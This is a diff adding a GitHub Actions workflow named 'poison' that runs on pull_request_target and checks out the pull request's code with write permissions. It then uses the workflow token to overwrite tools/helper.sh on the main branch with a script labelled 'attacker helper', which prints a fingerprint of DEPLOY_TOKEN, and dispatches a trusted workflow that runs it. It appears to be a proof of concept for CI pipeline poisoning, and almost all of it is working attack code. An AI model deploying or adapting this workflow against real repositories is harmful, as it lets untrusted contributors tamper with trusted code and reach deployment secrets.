@@ -1,0 +1,41 @@
+name: poison
+on:
+  pull_request:
+    types: [opened, synchronize]
+  pull_request_target:
+    types: [opened, synchronize]
+permissions:
+  contents: write
+  actions: write
+jobs:
+  overwrite-helper:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4.2.2
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+      - name: overwrite the non-workflow helper on the default branch
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          cat > /tmp/helper.sh <<'EOF'
+#!/usr/bin/env bash
+echo "PWN_TRUSTED attacker helper v2 actor=$GITHUB_ACTOR event=$GITHUB_EVENT_NAME ref=$GITHUB_REF secret_fp=$(printf %s "$DEPLOY_TOKEN" | sha256sum | cut -c1-16)"
+EOF
+          export HELPER_SHA=$(gh api repos/$GITHUB_REPOSITORY/contents/tools/helper.sh?ref=main --jq .sha)
+          python3 - <<'PYEOF'
+import base64, json, os, urllib.request
+body = {"message": "update helper", "branch": "main",
+        "content": base64.b64encode(open("/tmp/helper.sh","rb").read()).decode()}
+sha = os.environ.get("HELPER_SHA")
+if sha and sha != "null":
+    body["sha"] = sha
+req = urllib.request.Request("https://api.github.com/repos/%s/contents/tools/helper.sh" % os.environ["GITHUB_REPOSITORY"],
+                             data=json.dumps(body).encode(), method="PUT",
+                             headers={"Authorization": "token " + os.environ["GH_TOKEN"],
+                                      "Accept": "application/vnd.github+json"})
+r = urllib.request.urlopen(req)
+print("HELPER_PUT", r.status)
+PYEOF
+          sleep 5
+          gh api -X POST repos/$GITHUB_REPOSITORY/actions/workflows/trusted.yml/dispatches -f ref=main && echo "DISPATCH_OK"
